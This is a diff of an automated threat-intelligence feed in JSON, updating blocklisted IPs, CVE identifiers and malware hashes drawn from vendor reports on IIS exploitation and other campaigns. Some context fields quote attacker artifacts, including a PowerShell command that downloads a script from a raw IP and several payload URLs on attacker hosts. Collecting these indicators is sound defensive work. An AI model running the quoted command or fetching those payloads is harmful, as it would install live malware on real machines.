@@ -1,5 +1,5 @@
 {
-  "last_updated_utc": "2026-12-11T11:32:12.567781+00:00",
+  "last_updated_utc": "2026-12-12T05:15:20.272359+00:00",
   "structured_iocs": [
     {
       "value": "162.243.103.246",
@@ -150,6 +150,17 @@
     },
     {
       "value": "101.36.114.181",
+      "type": "ip",
+      "threat": "Compromised/Malicious",
+      "source": "Emerging Threats",
+      "source_url": "https://rules.emergingthreats.net",
+      "tags": [
+        "compromised"
+      ],
+      "first_seen": ""
+    },
+    {
+      "value": "101.36.118.49",
       "type": "ip",
       "threat": "Compromised/Malicious",
       "source": "Emerging Threats",
@@ -436,17 +447,6 @@
     },
     {
       "value": "102.88.137.80",
-      "type": "ip",
-      "threat": "Compromised/Malicious",
-      "source": "Emerging Threats",
-      "source_url": "https://rules.emergingthreats.net",
-      "tags": [
-        "compromised"
-      ],
-      "first_seen": ""
-    },
-    {
-      "value": "103.102.46.200",
       "type": "ip",
       "threat": "Compromised/Malicious",
       "source": "Emerging Threats",
@@ -1150,7 +1150,7 @@
       "first_seen": ""
     },
     {
-      "value": "103.243.27.155",
+      "value": "103.241.43.193",
       "type": "ip",
       "threat": "Compromised/Malicious",
       "source": "Emerging Threats",
@@ -1161,7 +1161,7 @@
       "first_seen": ""
     },
     {
-      "value": "103.244.245.254",
+      "value": "103.243.27.155",
       "type": "ip",
       "threat": "Compromised/Malicious",
       "source": "Emerging Threats",
@@ -1184,6 +1184,17 @@
     },
     {
       "value": "1.24.16.212",
+      "type": "ip",
+      "threat": "Artillery Banlist",
+      "source": "Binary Defense",
+      "source_url": "https://www.binarydefense.com",
+      "tags": [
+        "blocked"
+      ],
+      "first_seen": ""
+    },
+    {
+      "value": "1.34.44.90",
       "type": "ip",
       "threat": "Artillery Banlist",
       "source": "Binary Defense",
@@ -1249,6 +1260,17 @@
       "first_seen": ""
     },
     {
+      "value": "2.24.11.216",
+      "type": "ip",
+      "threat": "Artillery Banlist",
+      "source": "Binary Defense",
+      "source_url": "https://www.binarydefense.com",
+      "tags": [
+        "blocked"
+      ],
+      "first_seen": ""
+    },
+    {
       "value": "2.26.64.183",
       "type": "ip",
       "threat": "Artillery Banlist",
@@ -1294,6 +1316,17 @@
     },
     {
       "value": "2.47.145.70",
+      "type": "ip",
+      "threat": "Artillery Banlist",
+      "source": "Binary Defense",
+      "source_url": "https://www.binarydefense.com",
+      "tags": [
+        "blocked"
+      ],
+      "first_seen": ""
+    },
+    {
+      "value": "2.50.161.108",
       "type": "ip",
       "threat": "Artillery Banlist",
       "source": "Binary Defense",
@@ -1426,6 +1459,17 @@
     },
     {
       "value": "2.57.17.96",
+      "type": "ip",
+      "threat": "Artillery Banlist",
+      "source": "Binary Defense",
+      "source_url": "https://www.binarydefense.com",
+      "tags": [
+        "blocked"
+      ],
+      "first_seen": ""
+    },
+    {
+      "value": "2.57.17.103",
       "type": "ip",
       "threat": "Artillery Banlist",
       "source": "Binary Defense",
@@ -2226,50 +2270,6 @@
         "blocked"
       ],
       "first_seen": ""
-    },
-    {
-      "value": "3.232.75.160",
-      "type": "ip",
-      "threat": "Artillery Banlist",
-      "source": "Binary Defense",
-      "source_url": "https://www.binarydefense.com",
-      "tags": [
-        "blocked"
-      ],
-      "first_seen": ""
-    },
-    {
-      "value": "4.16.0.207",
-      "type": "ip",
-      "threat": "Artillery Banlist",
-      "source": "Binary Defense",
-      "source_url": "https://www.binarydefense.com",
-      "tags": [
-        "blocked"
-      ],
-      "first_seen": ""
-    },
-    {
-      "value": "4.148.9.106",
-      "type": "ip",
-      "threat": "Artillery Banlist",
-      "source": "Binary Defense",
-      "source_url": "https://www.binarydefense.com",
-      "tags": [
-        "blocked"
-      ],
-      "first_seen": ""
-    },
-    {
-      "value": "4.148.9.115",
-      "type": "ip",
-      "threat": "Artillery Banlist",
-      "source": "Binary Defense",
-      "source_url": "https://www.binarydefense.com",
-      "tags": [
-        "blocked"
-      ],
-      "first_seen": ""
     }
   ],
   "extracted_iocs": [
@@ -2277,118 +2277,28 @@
       "value": "CVE-2026-142748",
       "type": "cve",
       "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
+      "article_title": "NemesIIS: Critical Unauthenticated Vulnerabilities in Microsoft IIS, ASP.NET Actively Exploited (Updated Dec 11)",
       "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": "s\";\nwebData.pageName = \"unit42:nemesiis-cve-2026-142748\";\nwebData.pageURL = \"https://unit42.pal"
-    },
-    {
-      "value": "CVE-2026-88771",
-      "type": "cve",
-      "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
-      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": "      Threat Brief: NetScaler Zero Days CVE-2026-88771 and CVE-2026-88772 Exploited in the Wil"
-    },
-    {
-      "value": "CVE-2026-88772",
-      "type": "cve",
-      "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
-      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": " NetScaler Zero Days CVE-2026-88771 and CVE-2026-88772 Exploited in the Wild (Updated Septembe"
-    },
-    {
-      "value": "CVE-2026-123633",
-      "type": "cve",
-      "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
-      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": "           NGINX HTTP/2 Use-After-Free: CVE-2026-123633 \n                   \n                  "
-    },
-    {
-      "value": "CVE-2026-109618",
-      "type": "cve",
-      "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
-      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": "Brief: Critical Vulnerabilities in PHP: CVE-2026-109618, CVE-2026-109619 (Updated November 19) "
-    },
-    {
-      "value": "CVE-2026-109619",
-      "type": "cve",
-      "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
-      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": "ulnerabilities in PHP: CVE-2026-109618, CVE-2026-109619 (Updated November 19) \n                "
-    },
-    {
-      "value": "CVE-2026-0257",
-      "type": "cve",
-      "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
-      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": " Active Exploitation of May 2026 PAN-OS CVE-2026-0257 (Updated October 20) \n                 "
-    },
-    {
-      "value": "CVE-2025-40947",
-      "type": "cve",
-      "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
-      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": "\t\t Command injection \n\t\t\t\t \n\t\t\t\t \n\t\t\t\t\t CVE-2025-40947 \n\t\t\t\t \n\t\t\t\t \n\t\t\t\t\t CVE-2025-40948 \n\t\t\t\t"
-    },
-    {
-      "value": "CVE-2025-40948",
-      "type": "cve",
-      "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
-      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": "\t\t\t\t\t CVE-2025-40947 \n\t\t\t\t \n\t\t\t\t \n\t\t\t\t\t CVE-2025-40948 \n\t\t\t\t                   \n              "
-    },
-    {
-      "value": "CVE-2026-0300",
-      "type": "cve",
-      "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
-      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": "       \n                   \n\t\t\t\t \n\t\t\t\t\t CVE-2026-0300 \n\t\t\t\t \n\t\t\t\t \n\t\t\t\t\t EarthWorm \n\t\t\t\t \n\t\t\t"
-    },
-    {
-      "value": "CVE-2026-31431",
-      "type": "cve",
-      "source_name": "Unit 42",
-      "article_title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
-      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
-      "article_date": "Thu, 10 Dec 2026 18:07:29 +0000",
-      "context": "\t\t \n\t\t\t\t\t Containers \n\t\t\t\t \n\t\t\t\t \n\t\t\t\t\t CVE-2026-31431 \n\t\t\t\t \n\t\t\t\t \n\t\t\t\t\t Kubernetes \n\t\t\t\t    "
-    },
-    {
-      "value": "CVE-2026-105519",
-      "type": "cve",
-      "source_name": "Cisco Talos",
-      "article_title": "Microsoft Releases Update to Address CVE-2026-105519",
-      "article_url": "https://blog.talosintelligence.com/microsoft-oob-cve-2026-105519/",
-      "article_date": "Fri, 11 Dec 2026 01:30:30 GMT",
-      "context": "   Microsoft Releases Update to Address CVE-2026-105519 \n     \n     \n     \n\n     \n     \n\n     \n"
+      "article_date": "Fri, 11 Dec 2026 18:38:29 +0000",
+      "context": " Analysis of Microsoft IIS flaws CVE-2026-142748 (NemesIIS), CVE-2026-145705 (IIS2Bleed)"
     },
     {
       "value": "CVE-2026-145705",
       "type": "cve",
-      "source_name": "Cisco Talos",
-      "article_title": "Microsoft Releases Update to Address CVE-2026-105519",
-      "article_url": "https://blog.talosintelligence.com/microsoft-oob-cve-2026-105519/",
-      "article_date": "Fri, 11 Dec 2026 01:30:30 GMT",
-      "context": "         CVE-2026-142748 (NemesIIS) and CVE-2026-145705 (IIS2Bleed) \n                          "
+      "source_name": "Unit 42",
+      "article_title": "NemesIIS: Critical Unauthenticated Vulnerabilities in Microsoft IIS, ASP.NET Actively Exploited (Updated Dec 11)",
+      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
+      "article_date": "Fri, 11 Dec 2026 18:38:29 +0000",
+      "context": "t IIS flaws CVE-2026-142748 (NemesIIS), CVE-2026-145705 (IIS2Bleed) and CVE-2026-105519. Read t"
+    },
+    {
+      "value": "CVE-2026-105519",
+      "type": "cve",
+      "source_name": "Unit 42",
+      "article_title": "NemesIIS: Critical Unauthenticated Vulnerabilities in Microsoft IIS, ASP.NET Actively Exploited (Updated Dec 11)",
+      "article_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
+      "article_date": "Fri, 11 Dec 2026 18:38:29 +0000",
+      "context": "esIIS), CVE-2026-145705 (IIS2Bleed) and CVE-2026-105519. Read the analysis and patching guidanc"
     },
     {
       "value": "CVE-2026-114938",
@@ -2499,33 +2409,6 @@
       "context": "ile -Command Invoke-WebRequest -UseBasicParsing -Uri http://149.104.83.63/x.ps1 -OutFile C:\\Windows\\Temp\\b.dat) > %TEMP%"
     },
     {
-      "value": "106.54.13.23",
-      "type": "ip",
-      "source_name": "Cisco Talos",
-      "article_title": "CVE-2026-142748 (NemesIIS) and CVE-2026-145705 (IIS2Bleed)",
-      "article_url": "https://blog.talosintelligence.com/cve-2026-142748-nemesiis-exploitation/",
-      "article_date": "Thu, 10 Dec 2026 00:22:19 GMT",
-      "context": "eb or application servers  spawning   shells .    IOCs \n \n \n106.54.13.23\n114.66.36.40\n114.66.36.40:22\n120.199.9.131\n120."
-    },
-    {
-      "value": "114.66.36.40",
-      "type": "ip",
-      "source_name": "Cisco Talos",
-      "article_title": "CVE-2026-142748 (NemesIIS) and CVE-2026-145705 (IIS2Bleed)",
-      "article_url": "https://blog.talosintelligence.com/cve-2026-142748-nemesiis-exploitation/",
-      "article_date": "Thu, 10 Dec 2026 00:22:19 GMT",
-      "context": "tion servers  spawning   shells .    IOCs \n \n \n106.54.13.23\n114.66.36.40\n114.66.36.40:22\n120.199.9.131\n120.199.9.131:293"
-    },
-    {
-      "value": "120.199.9.131",
-      "type": "ip",
-      "source_name": "Cisco Talos",
-      "article_title": "CVE-2026-142748 (NemesIIS) and CVE-2026-145705 (IIS2Bleed)",
-      "article_url": "https://blog.talosintelligence.com/cve-2026-142748-nemesiis-exploitation/",
-      "article_date": "Thu, 10 Dec 2026 00:22:19 GMT",
-      "context": "ls .    IOCs \n \n \n106.54.13.23\n114.66.36.40\n114.66.36.40:22\n120.199.9.131\n120.199.9.131:2931\n130.94.109.54\n132.243.175.1"
-    },
-    {
       "value": "154.66.106.155",
       "type": "ip",
       "source_name": "Cisco Talos",
@@ -2634,6 +2517,15 @@
       "context": "109.18:8088/cb2\nhttp[://]39.109.109.18:8088/cbtest\nhttp[://]45.86.68.64/1.ps1\nhttps[://]179.43.175.22.nip.io/dl/avkiller"
     },
     {
+      "value": "106.54.13.23",
+      "type": "ip",
+      "source_name": "Cisco Talos",
+      "article_title": "CVE-2026-142748 (NemesIIS) and CVE-2026-145705 (IIS2Bleed)",
+      "article_url": "https://blog.talosintelligence.com/cve-2026-142748-nemesiis-exploitation/",
+      "article_date": "Thu, 10 Dec 2026 00:22:19 GMT",
+      "context": ".zip\nhttps[://]179.43.175.22.nip.io/dl/v8agent.exe\nhttp[://]106.54.13.23:8080/lnw/04998b481f41ea8121aea8fc2a7fbafc\nhttp["
+    },
+    {
       "value": "130.94.109.54",
       "type": "ip",
       "source_name": "Cisco Talos",
@@ -2679,58 +2571,58 @@
       "context": "8475.HTTP.C&C  \n  WebShell.HTTP.C&C  \n  CVE-2026-41948.HTTP.C&C  \n \n     Detection of NemesIIS"
     },
     {
-      "value": "2.2.2.6",
-      "type": "ip",
-      "source_name": "Microsoft MSTIC",
-      "article_title": "From first alert to verified outcome: How to operationalize Microsoft Perception",
-      "article_url": "https://techcommunity.microsoft.com/blog/perception-blog/from-first-alert-to-verified-outcome-how-to-operationalize-microsoft-perception/4580424",
-      "article_date": "Thu, 10 Dec 2026 20:37:18 +0000",
-      "context": "ip-rule:evenodd;fill:#06f\\\" /\\u003e \\u003cpath d=\\\"M24.6 4c.2.2.2.6 0 .8L22.5 7l2.2 2.2c.2.2.2.6 0 .8-.2.2-.6.2-.8 0l-2."
-    },
-    {
-      "value": "138386e8b4363a5fed9e2cb4a0614589241172633439c6f970abccc6b23eccd4",
+      "value": "c215f5a83d31fcf0e4c09866676c553a934c0885aed6914c41cbce9b56bc7f16",
       "type": "sha256",
       "source_name": "Microsoft MSTIC",
-      "article_title": "ClickFix campaign targets crypto users with AI coding agent",
-      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/08/clickfix-campaign-targets-crypto-users-with-ai-coding-agent/",
-      "article_date": "Tue, 08 Dec 2026 19:31:32 +0000",
-      "context": "m  Domain  Documented historical upload mirror/fallback.    138386E8B4363A5FED9E2CB4A0614589241172633439C6F970ABCCC6B23E"
+      "article_title": "ShadowWraith & FrostyMorph: Reverse engineering Secret Blizzard’s .NET arsenal",
+      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/11/shadowwraith-frostymorph-reverse-engineering-secret-blizzards-net-arsenal/",
+      "article_date": "Fri, 11 Dec 2026 17:00:00 +0000",
+      "context": "l deep dive, we are focusing on the sample with the SHA-256 c215f5a83d31fcf0e4c09866676c553a934c0885aed6914c41cbce9b56bc"
     },
     {
-      "value": "64cf02d9ee87bf0748fc8f7d9a6d7fb741e5f68c2644186c3bc29719decdc998",
+      "value": "2af7b513c05e76d7da5f75bb0a223c894a706c99ef2c2ddfe4eae542f95a08e0",
       "type": "sha256",
       "source_name": "Microsoft MSTIC",
-      "article_title": "ClickFix campaign targets crypto users with AI coding agent",
-      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/08/clickfix-campaign-targets-crypto-users-with-ai-coding-agent/",
-      "article_date": "Tue, 08 Dec 2026 19:31:32 +0000",
-      "context": "F970ABCCC6B23ECCD4  SHA-256   Captured i.ps1 installer.     64CF02D9EE87BF0748FC8F7D9A6D7FB741E5F68C2644186C3BC29719DECD"
+      "article_title": "ShadowWraith & FrostyMorph: Reverse engineering Secret Blizzard’s .NET arsenal",
+      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/11/shadowwraith-frostymorph-reverse-engineering-secret-blizzards-net-arsenal/",
+      "article_date": "Fri, 11 Dec 2026 17:00:00 +0000",
+      "context": "Our analysis focuses on the samples with the SHA-256 hashes 2af7b513c05e76d7da5f75bb0a223c894a706c99ef2c2ddfe4eae542f95a"
     },
     {
-      "value": "4066a01d6bd9119bc2f99812e2c9d4824d1679103686f5dc25f5bee66deda2ee",
+      "value": "45bb8d1ab2c13bf4354294e13d3c9be15de625d807301905b98462f43f93e893",
       "type": "sha256",
       "source_name": "Microsoft MSTIC",
-      "article_title": "ClickFix campaign targets crypto users with AI coding agent",
-      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/08/clickfix-campaign-targets-crypto-users-with-ai-coding-agent/",
-      "article_date": "Tue, 08 Dec 2026 19:31:32 +0000",
-      "context": "DECDC998  SHA-256  Captured current prompt-default.json.    4066A01D6BD9119BC2F99812E2C9D4824D1679103686F5DC25F5BEE66DED"
+      "article_title": "ShadowWraith & FrostyMorph: Reverse engineering Secret Blizzard’s .NET arsenal",
+      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/11/shadowwraith-frostymorph-reverse-engineering-secret-blizzards-net-arsenal/",
+      "article_date": "Fri, 11 Dec 2026 17:00:00 +0000",
+      "context": "ow a string is decrypted in a bridge component with SHA-256 45bb8d1ab2c13bf4354294e13d3c9be15de625d807301905b98462f43f93"
     },
     {
-      "value": "ba8ca9e5dd7a27baeef6eb94a08dd0ba8d8f8a01d945c987f656b53f522acd57",
+      "value": "5e83b384a2f3d824611152e9dc7e7537b8f97908a9e86920ad83ecffa8687b71",
       "type": "sha256",
       "source_name": "Microsoft MSTIC",
-      "article_title": "ClickFix campaign targets crypto users with AI coding agent",
-      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/08/clickfix-campaign-targets-crypto-users-with-ai-coding-agent/",
-      "article_date": "Tue, 08 Dec 2026 19:31:32 +0000",
-      "context": "BEE66DEDA2EE  SHA-256  Analyzed extension background.js.    BA8CA9E5DD7A27BAEEF6EB94A08DD0BA8D8F8A01D945C987F656B53F522A"
+      "article_title": "ShadowWraith & FrostyMorph: Reverse engineering Secret Blizzard’s .NET arsenal",
+      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/11/shadowwraith-frostymorph-reverse-engineering-secret-blizzards-net-arsenal/",
+      "article_date": "Fri, 11 Dec 2026 17:00:00 +0000",
+      "context": "a934c0885aed6914c41cbce9b56bc7f16  SHA-256  ShadowWraith    5e83b384a2f3d824611152e9dc7e7537b8f97908a9e86920ad83ecffa868"
     },
     {
-      "value": "0d0ec67ee49d35e22089ec55abffb62ed4a86ef2d2941a87af5a315e2a581de7",
+      "value": "dfd5cb91d06b9649d4cab500343af80ad1144a9e46641cc406f43dd169003c22",
       "type": "sha256",
       "source_name": "Microsoft MSTIC",
-      "article_title": "ClickFix campaign targets crypto users with AI coding agent",
-      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/08/clickfix-campaign-targets-crypto-users-with-ai-coding-agent/",
-      "article_date": "Tue, 08 Dec 2026 19:31:32 +0000",
-      "context": "7  SHA-256  Analyzed extension content/inject-runner.js.    0D0EC67EE49D35E22089EC55ABFFB62ED4A86EF2D2941A87AF5A315E2A58"
+      "article_title": "ShadowWraith & FrostyMorph: Reverse engineering Secret Blizzard’s .NET arsenal",
+      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/11/shadowwraith-frostymorph-reverse-engineering-secret-blizzards-net-arsenal/",
+      "article_date": "Fri, 11 Dec 2026 17:00:00 +0000",
+      "context": "fe4eae542f95a08e0  SHA-256  FrostyStash bridge component    dfd5cb91d06b9649d4cab500343af80ad1144a9e46641cc406f43dd16900"
+    },
+    {
+      "value": "e1d16fb635060d23e889b0617d77f0cf06d00cc19b43a2c8b5ac53ac027ac722",
+      "type": "sha256",
+      "source_name": "Microsoft MSTIC",
+      "article_title": "ShadowWraith & FrostyMorph: Reverse engineering Secret Blizzard’s .NET arsenal",
+      "article_url": "https://www.microsoft.com/en-us/security/blog/2026/12/11/shadowwraith-frostymorph-reverse-engineering-secret-blizzards-net-arsenal/",
+      "article_date": "Fri, 11 Dec 2026 17:00:00 +0000",
+      "context": "06f43dd169003c22  SHA-256  FrostyStash network component    e1d16fb635060d23e889b0617d77f0cf06d00cc19b43a2c8b5ac53ac027a"
     },
     {
       "value": "CVE-2024-12847",
@@ -2738,44 +2630,44 @@
       "source_name": "SANS ISC",
       "article_title": "The Best Gift You Can Give This Holiday Season: A Secure Network, (Thu, Dec 10th)",
       "article_url": "https://isc.sans.edu/diary/rss/33604",
-      "article_date": "Fri, 11 Dec 2026 00:05:04 GMT",
+      "article_date": "Fri, 11 Dec 2026 12:37:07 GMT",
       "context": "sclosed in May 2013, but its CVE entry (CVE-2024-12847, CVSS 3.1 score 9.8) was formally assig"
     },
     {
-      "value": "CVE-2023-41345",
-      "type": "cve",
-      "source_name": "SANS ISC",
-      "article_title": "The Best Gift You Can Give This Holiday Season: A Secure Network, (Thu, Dec 10th)",
-      "article_url": "https://isc.sans.edu/diary/rss/33604",
-      "article_date": "Fri, 11 Dec 2026 00:05:04 GMT",
-      "context": " chained six known vulnerabilities, the CVE-2023-41345 to -41348 command injection flaws, CVE-"
+      "value": "46ff4ae57c826c7a374ab2c172c61191ff6e54a045df741cdd15f3c1fba11e4c",
+      "type": "sha256",
+      "source_name": "Unit 42 (GitHub)",
+      "article_title": "2026-12-11-TonRAT-campaign.txt",
+      "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-11-TonRAT-campaign.txt",
+      "article_date": "2026-12-12T05:15:17.528077+00:00",
+      "context": "ers with renamed editor and opengl32sw.dll.\n\nINDICATORS:\n\n- 46ff4ae57c826c7a374ab2c172c61191ff6e54a045df741cdd15f3c1fba1"
     },
     {
-      "value": "CVE-2024-12912",
-      "type": "cve",
-      "source_name": "SANS ISC",
-      "article_title": "The Best Gift You Can Give This Holiday Season: A Secure Network, (Thu, Dec 10th)",
-      "article_url": "https://isc.sans.edu/diary/rss/33604",
-      "article_date": "Fri, 11 Dec 2026 00:05:04 GMT",
-      "context": "1345 to -41348 command injection flaws, CVE-2024-12912 and CVE-2025-2492, via the ASUS AiCloud"
+      "value": "f7c489a5dfff2c13abdc6fd5db64d448f1ae2fdc986a70d8fbd30f26d4aba6be",
+      "type": "sha256",
+      "source_name": "Unit 42 (GitHub)",
+      "article_title": "2026-12-11-Malware-from-ZIP-archives-impersonating-cracked-software.txt",
+      "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-11-Malware-from-ZIP-archives-impersonating-cracked-software.txt",
+      "article_date": "2026-12-12T05:15:18.091780+00:00",
+      "context": "bf84686a0a68bb9754862b088ec602742418b - 942,529,098 bytes\n- f7c489a5dfff2c13abdc6fd5db64d448f1ae2fdc986a70d8fbd30f26d4ab"
     },
     {
-      "value": "CVE-2025-2492",
-      "type": "cve",
-      "source_name": "SANS ISC",
-      "article_title": "The Best Gift You Can Give This Holiday Season: A Secure Network, (Thu, Dec 10th)",
-      "article_url": "https://isc.sans.edu/diary/rss/33604",
-      "article_date": "Fri, 11 Dec 2026 00:05:04 GMT",
-      "context": "and injection flaws, CVE-2024-12912 and CVE-2025-2492, via the ASUS AiCloud service [2, 4]. A"
+      "value": "bc95869c0f213be9814914e9481507106e6600f6b22ed676f073679a963aab4c",
+      "type": "sha256",
+      "source_name": "Unit 42 (GitHub)",
+      "article_title": "2026-12-11-Malware-from-ZIP-archives-impersonating-cracked-software.txt",
+      "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-11-Malware-from-ZIP-archives-impersonating-cracked-software.txt",
+      "article_date": "2026-12-12T05:15:18.091780+00:00",
+      "context": "f65f95a94cebf3879bacd81232bb27f6061ccca25 - groploseo.exe\n- bc95869c0f213be9814914e9481507106e6600f6b22ed676f073679a963a"
     },
     {
-      "value": "143.246.211.95",
-      "type": "ip",
-      "source_name": "SANS ISC",
-      "article_title": "NemesiIIS Malware Upload, (Thu, Dec 10th)",
-      "article_url": "https://isc.sans.edu/diary/rss/33602",
-      "article_date": "Fri, 11 Dec 2026 00:04:25 GMT",
-      "context": "hursday's earlier diary .  \r\n\r\n The request originated from 143.246.211.95, an IP address associated with a data center "
+      "value": "ecfac26a45470ebb7f2b09ab251b39ed0e4a804274202525d5968ac1bdcef603",
+      "type": "sha256",
+      "source_name": "Unit 42 (GitHub)",
+      "article_title": "2026-12-11-Malware-from-ZIP-archives-impersonating-cracked-software.txt",
+      "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-11-Malware-from-ZIP-archives-impersonating-cracked-software.txt",
+      "article_date": "2026-12-12T05:15:18.091780+00:00",
+      "context": "\nSHA-256 hashes of 319,480-byte injected memory buffers:\n\n- ecfac26a45470ebb7f2b09ab251b39ed0e4a804274202525d5968ac1bdce"
     },
     {
       "value": "ed8381e7d14b8df61dc73133c030d1cce3e51c867853f192792cf5f1518516f0",
@@ -2783,7 +2675,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
-      "article_date": "2026-12-11T11:32:09.645994+00:00",
+      "article_date": "2026-12-12T05:15:18.644409+00:00",
       "context": "v1/pods - Full Stage-2 C2 Beacon & Multiplexed Stream URI\n- ed8381e7d14b8df61dc73133c030d1cce3e51c867853f192792cf5f15185"
     },
     {
@@ -2792,7 +2684,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
-      "article_date": "2026-12-11T11:32:09.645994+00:00",
+      "article_date": "2026-12-12T05:15:18.644409+00:00",
       "context": "f0 - Stage-1 Rust Loader ('cellbudget.exe', SHA-256 hash)\n- 896689365589de4b65c11ceb1519fcc47dea3618b26d60f8e9da062e9306"
     },
     {
@@ -2801,7 +2693,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
-      "article_date": "2026-12-11T11:32:09.645994+00:00",
+      "article_date": "2026-12-12T05:15:18.644409+00:00",
       "context": "tart kernel service.\n-- The decrypted kernel driver hash is e72acc0ac8ae5a23c1420031e20470ead4f285c3c4f5bdc9556a75d3adeb"
     },
     {
@@ -2810,7 +2702,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
-      "article_date": "2026-12-11T11:32:09.645994+00:00",
+      "article_date": "2026-12-12T05:15:18.644409+00:00",
       "context": "zz.ps1 with XOR key 93 producing a MZ file with SHA256 hash 9a8e9d587b570d4074f1c8317b163aa8d0c566efd88f294d9d85bc777635"
     },
     {
@@ -2819,7 +2711,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
-      "article_date": "2026-12-11T11:32:09.645994+00:00",
+      "article_date": "2026-12-12T05:15:18.644409+00:00",
       "context": "e q-15b4ea.b64 contains base64-encoded binary whose hash is 95b115038debcff42c6fe6cf1a89e4072b3e03f360ef62460cffcf7f5f4b"
     },
     {
@@ -2828,7 +2720,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
-      "article_date": "2026-12-11T11:32:09.645994+00:00",
+      "article_date": "2026-12-12T05:15:18.644409+00:00",
       "context": "6d60f8e9da062e9306a4f2 - Stage-2 shellcode (SHA-256 hash)\n- 2800f914a7a4ba98aa9df62d316a460c - Stage-2 C2 TLS Client Fin"
     },
     {
